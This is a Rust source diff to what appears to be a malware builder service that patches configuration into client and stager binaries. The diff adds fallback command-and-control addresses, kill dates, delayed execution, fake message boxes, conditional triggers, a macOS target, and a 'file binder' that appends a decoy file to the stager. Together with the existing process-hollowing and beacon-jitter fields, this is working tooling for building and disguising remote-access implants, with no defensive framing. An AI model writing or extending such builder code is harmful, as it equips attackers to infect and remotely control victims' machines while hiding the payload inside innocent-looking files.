@@ -39,6 +39,15 @@ pub struct TriggerBuildRequest {
     pub stager_exec: String,
     pub hollow_target: String,
     pub stager_debug: bool,
+    pub kill_date: Option<u64>,
+    pub fallback_ip: Option<String>,
+    pub fallback_port: Option<String>,
+    pub delay_execution: Option<u64>,
+    pub msgbox_title: Option<String>,
+    pub msgbox_message: Option<String>,
+    pub msgbox_icon: Option<String>,
+    pub bound_file: Option<String>,
+    pub conditions: Option<Vec<serde_json::Value>>,
 }
 
 pub async fn create_build(
@@ -261,6 +270,7 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
         "windows-x86" => Some("i686-pc-windows-msvc"),
         "windows-x64" => None,
         "linux-x64" => Some("x86_64-unknown-linux-gnu"),
+        "macos-x64" => Some("x86_64-apple-darwin"),
         _ => None,
     };
     
@@ -317,7 +327,15 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
         "server_port": req.server_port,
         "server_name": req.server_name,
         "sleep_interval": req.sleep_interval,
-        "jitter_pct": req.jitter_pct
+        "jitter_pct": req.jitter_pct,
+        "kill_date": req.kill_date,
+        "fallback_ip": req.fallback_ip,
+        "fallback_port": req.fallback_port,
+        "delay_execution": req.delay_execution,
+        "msgbox_title": req.msgbox_title,
+        "msgbox_message": req.msgbox_message,
+        "msgbox_icon": req.msgbox_icon,
+        "conditions": req.conditions
     }).to_string();
 
     let mut client_bytes = tokio::fs::read(&client_template_path).await.map_err(|e| ApiError::Internal(e.to_string()))?;
@@ -327,15 +345,15 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
         let start = pos + client_magic.len();
         let payload_bytes = client_json.as_bytes();
         
-        if payload_bytes.len() > 1024 {
-            log_accumulator.push_str("✗ Client config JSON exceeds 1024 bytes\n");
+        if payload_bytes.len() > 2048 {
+            log_accumulator.push_str("✗ Client config JSON exceeds 2048 bytes\n");
             update_progress("failed", None, None, &log_accumulator).await;
             return Err(ApiError::Internal("Client config too large".into()));
         }
         
         client_bytes[start..start + payload_bytes.len()].copy_from_slice(payload_bytes);
         // zero remaining space
-        for i in start + payload_bytes.len()..start + 1024 {
+        for i in start + payload_bytes.len()..start + 2048 {
             client_bytes[i] = 0;
         }
         log_accumulator.push_str("✓ Client binary patched instantly.\n");
@@ -414,6 +432,20 @@ async fn run_background_build(build_id: i64, req: TriggerBuildRequest, db: sqlx:
             // zero remaining space
             for i in start + payload_bytes.len()..start + 1024 {
                 stager_bytes[i] = 0;
+            }
+            update_progress("building", None, None, &log_accumulator).await;
+            
+            // -- File Binder Overlay --
+            if let Some(bound_path) = &req.bound_file {
+                if let Ok(bound_bytes) = tokio::fs::read(bound_path).await {
+                    stager_bytes.extend_from_slice(&bound_bytes);
+                    let size_bytes = (bound_bytes.len() as u64).to_le_bytes();
+                    stager_bytes.extend_from_slice(&size_bytes);
+                    stager_bytes.extend_from_slice(b"CUMBIND1");
+                    log_accumulator.push_str(&format!("✓ Injected bound file overlay ({} bytes)\n", bound_bytes.len()));
+                } else {
+                    log_accumulator.push_str("✗ Failed to read bound file\n");
+                }
             }
             log_accumulator.push_str("✓ Stager binary patched instantly.\n");
         } else {
